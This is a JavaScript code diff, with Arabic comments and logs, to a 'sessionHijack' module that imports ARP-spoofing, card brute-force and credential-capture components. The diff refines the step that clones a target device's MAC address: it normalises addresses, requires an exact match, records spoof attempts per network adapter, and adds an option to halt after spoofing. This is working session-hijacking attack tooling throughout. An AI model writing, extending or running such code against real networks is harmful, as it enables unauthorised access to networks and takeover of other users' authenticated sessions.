@@ -9,6 +9,7 @@ const arpSpoofer = require('./arp-spoofer');
 const sessionStore = require('./session-store');
 const cardBruteForce = require('./card-bruteforce');
 const credentialCapture = require('./credential-capture');
+const adapterStore = require('./adapter-store');
 const config = require('../../config/default.json');
 
 const CHECK_SCRIPT = path.join(__dirname, '..', '..', 'scripts', 'check-session.ps1');
@@ -74,6 +75,12 @@ function runPowerShell(scriptPath, args) {
 
 async function sleep(ms) {
   return new Promise(r => setTimeout(r, ms));
+}
+
+// توحيد صيغة MAC (بلا فواصل، أحرف كبيرة) للمقارنة الحرفية 100%
+function normalizeMac(mac) {
+  if (!mac) return '';
+  return String(mac).toUpperCase().replace(/[-:]/g, '');
 }
 
 function emitStep(step, status, data) {
@@ -630,14 +637,14 @@ const sessionHijack = {
       emitStep('spoof_mac', 'running');
       emitLog(`🔄 تغيير MAC إلى ${targetMac}`);
 
+      const adapterTag = adapterStore.getAdapterTag();
+      if (adapterTag.adapter) emitLog(`🖧 كرت الشبكة المستخدم: ${adapterTag.adapter}`);
+      const targetClean = normalizeMac(targetMac);
+
       let skipSpoof = false;
       try {
         const currentMac = await wifiManager.getCurrentMac();
-        const currentLaa = parseInt(currentMac.replace(/[:-]/g, '').substring(0, 2), 16);
-        const targetClean = targetMac.replace(/[:-]/g, '').toUpperCase();
-        const targetLaaFixed = ((parseInt(targetClean.substring(0, 2), 16) | 0x02) & 0xFE).toString(16).toUpperCase().padStart(2, '0') + targetClean.substring(2);
-        const currentClean = currentMac.replace(/[:-]/g, '').toUpperCase();
-        if (currentClean === targetClean || currentClean === targetLaaFixed) {
+        if (normalizeMac(currentMac) === targetClean) {
           emitLog(`✅ MAC مطابق مسبقاً — تخطي التغيير`);
           macSpoofed = true;
           skipSpoof = true;
@@ -645,20 +652,53 @@ const sessionHijack = {
       } catch {}
 
       if (!skipSpoof) {
-        const firstByte = parseInt(targetMac.replace(/[:-]/g, '').substring(0, 2), 16);
-        const hasLaaBit = (firstByte & 0x02) !== 0;
-        if (hasLaaBit) {
-          await wifiManager.spoofMac(targetMac, { noLaaFix: true });
-        } else {
-          emitLog(`⚠️ MAC الهدف UAA (LAA=0) — سيتم تعديل LAA bit تلقائياً`, 'warn');
-          await wifiManager.spoofMac(targetMac);
+        const firstByte = parseInt(targetClean.substring(0, 2), 16);
+        if ((firstByte & 0x02) === 0) {
+          emitLog(`ℹ️ MAC الهدف UAA (LAA=0) — سيُطبَّق حرفياً بدون تعديل LAA bit`, 'warn');
         }
-        macSpoofed = true;
+        try {
+          await wifiManager.spoofMac(targetMac, { noLaaFix: true, adapterName: adapterTag.adapter || undefined });
+          macSpoofed = true;
+        } catch (spoofErr) {
+          adapterStore.recordSpoofAttempt(targetMac, false, spoofErr.message, adapterTag.adapter);
+          emitLog(`❌ فشل تغيير MAC: ${spoofErr.message}`, 'error');
+          emitStep('spoof_mac', 'failed');
+          return complete(false, null, null, strategy);
+        }
       }
 
-      hijackProgress.progress = 40;
+      hijackProgress.progress = 45;
+
+      // التحقق الحرفي 100% — لا تُقبل عناوين مقاربة
+      const verifyMac = async () => {
+        try {
+          const cur = await wifiManager.getCurrentMac();
+          return normalizeMac(cur) === targetClean;
+        } catch { return false; }
+      };
+      const macExact = await verifyMac();
+      if (!macExact) {
+        adapterStore.recordSpoofAttempt(targetMac, false, 'العنوان المطبّق لا يطابق الهدف 100%', adapterTag.adapter);
+        emitLog(`❌ العنوان المطبّق لا يطابق الهدف 100% — تُعتبر العملية فاشلة (لا تُقبل عناوين مقاربة)`, 'error');
+        emitStep('spoof_mac', 'failed', { verified: false });
+        return complete(false, { macVerified: false }, null, strategy);
+      }
+
+      adapterStore.recordSpoofAttempt(targetMac, true, null, adapterTag.adapter);
+      hijackProgress.progress = 60;
       emitStep('spoof_mac', 'done', targetMac);
-      emitLog(`✅ MAC تم التغيير: ${originalMac} ← ${targetMac}`);
+      emitLog(`✅ MAC مطابق 100%: ${originalMac} ← ${targetMac}`, 'success');
+
+      // ===== إيقاف الخطوات اللاحقة مؤقتاً بعد انتحال MAC =====
+      if (config?.hijack?.stopAfterMacSpoof !== false) {
+        emitLog(`⏸️ إيقاف خطوات الاختراق اللاحقة مؤقتاً (انتظار الاتصال / IP / الهوتسبوت) — مع الإبقاء على خطوات ما قبل MAC`, 'warn');
+        return complete(true, {
+          macSpoofed: true,
+          stoppedAfterMac: true,
+          adapter: adapterTag.adapter || '',
+          adapterMac: adapterTag.adapterMac || '',
+        }, null, 'mac-spoofed');
+      }
 
       emitStep('wait_for_connection', 'running');
       emitLog(`📶 انتظار الاتصال بالشبكة...`);
@@ -713,15 +753,6 @@ const sessionHijack = {
         emitLog(`⚠️ فحص الاتصال: ${e.message.slice(0, 150)}`);
       }
 
-      const verifyMac = async () => {
-        try {
-          const cur = await wifiManager.getCurrentMac();
-          const curNorm = cur.replace(/[:-]/g, '').toUpperCase();
-          const tgtNorm = targetMac.replace(/[:-]/g, '').toUpperCase();
-          const tgtLaa = ((parseInt(tgtNorm.substring(0, 2), 16) | 0x02) & 0xFE).toString(16).toUpperCase() + tgtNorm.substring(2);
-          return curNorm === tgtNorm || curNorm === tgtLaa;
-        } catch { return false; }
-      };
       const verifyIp = async () => {
         try {
           const { execFileSync } = require('child_process');
@@ -974,12 +1005,19 @@ const sessionHijack = {
       || available.find(a => a.confidence === 'medium')
       || available[0];
 
+    // محاولة سابقة لتغيير MAC إلى هذا الهدف على الكرت المختار (known=false → غير معروف)
+    const priorAttempt = adapterStore.getPriorAttempt(targetMac);
+    const selectedAdapter = adapterStore.getSelected();
+
     return {
       targetIp, targetMac, gatewayIp,
       strategies: available,
       recommendation: recommendation ? recommendation.id : 'smart-auto',
       cardCount: cards.length,
       apiEnabled: api.enabled,
+      adapter: (selectedAdapter && selectedAdapter.name) || '',
+      adapterMac: (selectedAdapter && (selectedAdapter.permanentAddress || selectedAdapter.macAddress)) || '',
+      priorAttempt,
     };
   },
 
